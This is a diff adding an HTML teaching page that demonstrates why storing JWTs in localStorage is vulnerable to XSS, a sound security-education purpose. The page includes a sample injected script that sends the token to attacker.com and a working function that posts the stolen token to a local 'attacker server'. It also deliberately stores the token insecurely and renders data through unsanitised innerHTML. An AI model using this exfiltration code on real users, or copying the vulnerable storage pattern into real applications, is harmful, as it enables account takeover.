@@ -1,0 +1,404 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Method 1 — localStorage Token Storage</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: system-ui, sans-serif;
+      background: #0f172a;
+      color: #e2e8f0;
+      min-height: 100vh;
+      padding: 2rem;
+    }
+
+    h1 { font-size: 1.4rem; font-weight: 700; }
+    h2 { font-size: 1rem; font-weight: 600; margin-bottom: .75rem; }
+
+    .badge {
+      display: inline-block;
+      padding: .2rem .6rem;
+      border-radius: 999px;
+      font-size: .75rem;
+      font-weight: 700;
+      letter-spacing: .05em;
+      text-transform: uppercase;
+    }
+    .badge-danger  { background: #7f1d1d; color: #fca5a5; }
+    .badge-warning { background: #78350f; color: #fcd34d; }
+    .badge-info    { background: #1e3a5f; color: #93c5fd; }
+
+    header {
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      margin-bottom: 2rem;
+      padding-bottom: 1rem;
+      border-bottom: 1px solid #1e293b;
+    }
+
+    .grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1.5rem;
+    }
+
+    @media (max-width: 768px) { .grid { grid-template-columns: 1fr; } }
+
+    .card {
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: .75rem;
+      padding: 1.25rem;
+    }
+
+    .card-danger  { border-color: #7f1d1d; }
+    .card-warning { border-color: #78350f; }
+
+    label { display: block; font-size: .8rem; color: #94a3b8; margin-bottom: .3rem; }
+
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: .5rem .75rem;
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: .4rem;
+      color: #e2e8f0;
+      font-size: .9rem;
+      margin-bottom: .75rem;
+      outline: none;
+    }
+
+    input:focus { border-color: #3b82f6; }
+
+    button {
+      padding: .5rem 1rem;
+      border: none;
+      border-radius: .4rem;
+      font-size: .85rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: opacity .15s;
+    }
+    button:hover   { opacity: .85; }
+    button:disabled { opacity: .4; cursor: default; }
+
+    .btn-primary { background: #3b82f6; color: white; }
+    .btn-danger  { background: #dc2626; color: white; }
+    .btn-ghost   { background: #334155; color: #e2e8f0; }
+    .btn-sm      { padding: .3rem .7rem; font-size: .78rem; }
+
+    .row { display: flex; gap: .5rem; flex-wrap: wrap; margin-bottom: .75rem; }
+
+    .token-box {
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: .4rem;
+      padding: .75rem;
+      font-family: monospace;
+      font-size: .72rem;
+      word-break: break-all;
+      color: #4ade80;
+      min-height: 2.5rem;
+      line-height: 1.5;
+    }
+
+    .token-box.empty { color: #64748b; font-style: italic; }
+
+    .log {
+      background: #020617;
+      border: 1px solid #1e293b;
+      border-radius: .4rem;
+      padding: .75rem;
+      font-family: monospace;
+      font-size: .78rem;
+      line-height: 1.7;
+      min-height: 6rem;
+      max-height: 12rem;
+      overflow-y: auto;
+    }
+
+    .log-entry { display: flex; gap: .5rem; }
+    .log-time  { color: #475569; flex-shrink: 0; }
+    .log-ok    { color: #4ade80; }
+    .log-err   { color: #f87171; }
+    .log-warn  { color: #fbbf24; }
+    .log-info  { color: #93c5fd; }
+    .log-attack { color: #f87171; font-weight: bold; }
+
+    .profile-data {
+      background: #0f172a;
+      border-radius: .4rem;
+      padding: .75rem;
+      font-size: .85rem;
+      line-height: 1.8;
+    }
+    .profile-data strong { color: #93c5fd; }
+
+    .attack-result {
+      margin-top: .75rem;
+      padding: .75rem;
+      background: #2d0a0a;
+      border: 1px solid #7f1d1d;
+      border-radius: .4rem;
+      font-family: monospace;
+      font-size: .78rem;
+      word-break: break-all;
+      color: #fca5a5;
+      display: none;
+    }
+
+    .divider {
+      border: none;
+      border-top: 1px solid #1e293b;
+      margin: 1rem 0;
+    }
+
+    .note {
+      font-size: .78rem;
+      color: #64748b;
+      margin-top: .5rem;
+      line-height: 1.5;
+    }
+    .note strong { color: #94a3b8; }
+  </style>
+</head>
+<body>
+
+<header>
+  <div>
+    <h1>Method 1 — Direct API with localStorage</h1>
+    <p style="font-size:.85rem; color:#94a3b8; margin-top:.3rem">
+      SPA calls the API directly. Token is stored in <code>localStorage</code>.
+    </p>
+  </div>
+  <span class="badge badge-danger">Vulnerable to XSS</span>
+</header>
+
+<div class="grid">
+
+  <!-- LEFT: Login & Profile -->
+  <div style="display:flex; flex-direction:column; gap:1.25rem;">
+
+    <div class="card" id="login-card">
+      <h2>Login</h2>
+      <label>Username</label>
+      <input type="text" id="username" value="alice" />
+      <label>Password</label>
+      <input type="password" id="password" value="password123" />
+      <div class="row">
+        <button class="btn-primary" onclick="login()">Login</button>
+      </div>
+      <p class="note">
+        On login, the API returns a JWT. This page stores it in
+        <strong>localStorage</strong> and reads it back on every API call.
+      </p>
+    </div>
+
+    <div class="card" id="profile-card" style="display:none;">
+      <h2>Protected Data <span class="badge badge-info" style="font-size:.7rem;">GET /api/profile</span></h2>
+      <div class="profile-data" id="profile-data"></div>
+      <div class="row" style="margin-top:.75rem;">
+        <button class="btn-primary btn-sm" onclick="fetchProfile()">Fetch Profile</button>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2>Activity Log</h2>
+      <div class="log" id="log"></div>
+    </div>
+
+  </div>
+
+  <!-- RIGHT: Token Inspector & XSS Demo -->
+  <div style="display:flex; flex-direction:column; gap:1.25rem;">
+
+    <div class="card">
+      <h2>localStorage Inspector</h2>
+      <p class="note" style="margin-bottom:.75rem;">
+        The token below lives in your browser's <strong>localStorage</strong>.
+        Any JavaScript on this page — including injected scripts — can read it.
+      </p>
+      <label>localStorage.getItem('access_token')</label>
+      <div class="token-box empty" id="token-display">No token stored</div>
+      <div class="row" style="margin-top:.75rem;">
+        <button class="btn-ghost btn-sm" onclick="refreshTokenDisplay()">Refresh</button>
+      </div>
+    </div>
+
+    <div class="card card-danger">
+      <h2>XSS Attack Simulation <span class="badge badge-danger">Demo</span></h2>
+      <p class="note" style="margin-bottom:.75rem;">
+        Imagine an attacker injected this script into the page — via a
+        comment field, a compromised CDN, or an unsanitized URL parameter:
+      </p>
+      <pre style="background:#0f172a; padding:.75rem; border-radius:.4rem; font-size:.75rem; color:#fca5a5; line-height:1.6; margin-bottom:.75rem; overflow-x:auto;"
+><code>// Injected attacker script
+const stolen = localStorage.getItem('access_token');
+fetch('https://attacker.com/steal?t=' + stolen);</code></pre>
+      <button class="btn-danger" onclick="simulateXss()">Run Simulated XSS</button>
+      <div class="attack-result" id="attack-result"></div>
+      <p class="note" style="margin-top:.75rem;">
+        <strong>Impact:</strong> The token is exfiltrated and can be replayed from
+        any machine — no further access to the victim's browser needed.
+        The attacker is now fully authenticated.
+      </p>
+    </div>
+
+    <div class="card card-warning">
+      <h2>Why This Is Dangerous</h2>
+      <ul style="font-size:.82rem; line-height:2; padding-left:1.25rem; color:#cbd5e1;">
+        <li>Any JS on the page can call <code>localStorage.getItem()</code></li>
+        <li>Third-party scripts (analytics, ads, CDNs) run in your origin</li>
+        <li>A single vulnerable dependency exposes every user's token</li>
+        <li>Stolen tokens can be replayed remotely — no browser access needed</li>
+        <li>No logout mechanism can revoke a stolen token before it expires</li>
+      </ul>
+    </div>
+
+  </div>
+</div>
+
+<script>
+  const API = 'http://localhost:3010';
+
+  function log(message, type = 'info') {
+    const el = document.getElementById('log');
+    const time = new Date().toLocaleTimeString();
+    const entry = document.createElement('div');
+    entry.className = 'log-entry';
+    entry.innerHTML = `<span class="log-time">${time}</span><span class="log-${type}">${message}</span>`;
+    el.appendChild(entry);
+    el.scrollTop = el.scrollHeight;
+  }
+
+  function refreshTokenDisplay() {
+    const token = localStorage.getItem('access_token');
+    const el = document.getElementById('token-display');
+    if (token) {
+      el.textContent = token;
+      el.classList.remove('empty');
+    } else {
+      el.textContent = 'No token stored';
+      el.classList.add('empty');
+    }
+  }
+
+  async function login() {
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+
+    log(`POST ${API}/auth/login — credentials: { username: "${username}" }`, 'info');
+
+    try {
+      const res = await fetch(`${API}/auth/login`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ username, password }),
+      });
+
+      const data = await res.json();
+
+      if (!res.ok) {
+        log(`Login failed: ${data.error}`, 'err');
+        return;
+      }
+
+      // Store the JWT in localStorage — this is the vulnerable part
+      localStorage.setItem('access_token', data.token);
+      log('Login success — JWT stored in localStorage', 'ok');
+      log('⚠ Token is now readable by any JavaScript on this page', 'warn');
+
+      refreshTokenDisplay();
+      document.getElementById('profile-card').style.display = '';
+      fetchProfile();
+
+    } catch (err) {
+      log(`Network error: ${err.message}`, 'err');
+    }
+  }
+
+  async function fetchProfile() {
+    const token = localStorage.getItem('access_token');
+
+    if (!token) {
+      log('No token in localStorage — please log in first', 'err');
+      return;
+    }
+
+    log(`GET ${API}/api/profile — reading token from localStorage`, 'info');
+
+    try {
+      const res = await fetch(`${API}/api/profile`, {
+        headers: { 'Authorization': `Bearer ${token}` },
+      });
+
+      const data = await res.json();
+
+      if (!res.ok) {
+        log(`Profile fetch failed: ${data.error}`, 'err');
+        return;
+      }
+
+      log('Profile data received', 'ok');
+
+      document.getElementById('profile-data').innerHTML = `
+        <strong>Name:</strong> ${data.name}<br>
+        <strong>Username:</strong> ${data.username}<br>
+        <strong>Role:</strong> ${data.role}<br>
+        <strong>Message:</strong> ${data.message}
+      `;
+
+    } catch (err) {
+      log(`Network error: ${err.message}`, 'err');
+    }
+  }
+
+  async function simulateXss() {
+    // This is exactly what an injected attacker script would do
+    const token = localStorage.getItem('access_token');
+    const resultEl = document.getElementById('attack-result');
+
+    if (!token) {
+      resultEl.style.display = 'block';
+      resultEl.textContent = '⚠ No token found — log in first, then run the attack.';
+      return;
+    }
+
+    log('💀 [XSS] Injected script running: localStorage.getItem("access_token")', 'attack');
+    log('💀 [XSS] Exfiltrating token to attacker server...', 'attack');
+
+    // Actually send the stolen token to the attacker server
+    await fetch('http://localhost:3099/steal', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        token,
+        origin:    location.href,
+        userAgent: navigator.userAgent,
+      }),
+    });
+
+    log('💀 [XSS] Token sent to http://localhost:3099 — check the attacker dashboard', 'attack');
+
+    resultEl.style.display = 'block';
+    resultEl.innerHTML = `
+      <strong>💀 Token exfiltrated to attacker server:</strong><br><br>
+      ${token}<br><br>
+      <span style="color:#f87171;">View stolen tokens at <a href="http://localhost:3099" target="_blank" style="color:#fca5a5;">http://localhost:3099</a></span>
+    `;
+  }
+
+  // Initialize display on page load
+  refreshTokenDisplay();
+  if (localStorage.getItem('access_token')) {
+    document.getElementById('profile-card').style.display = '';
+    log('Existing token found in localStorage from previous session', 'warn');
+  }
+</script>
+
+</body>
+</html>
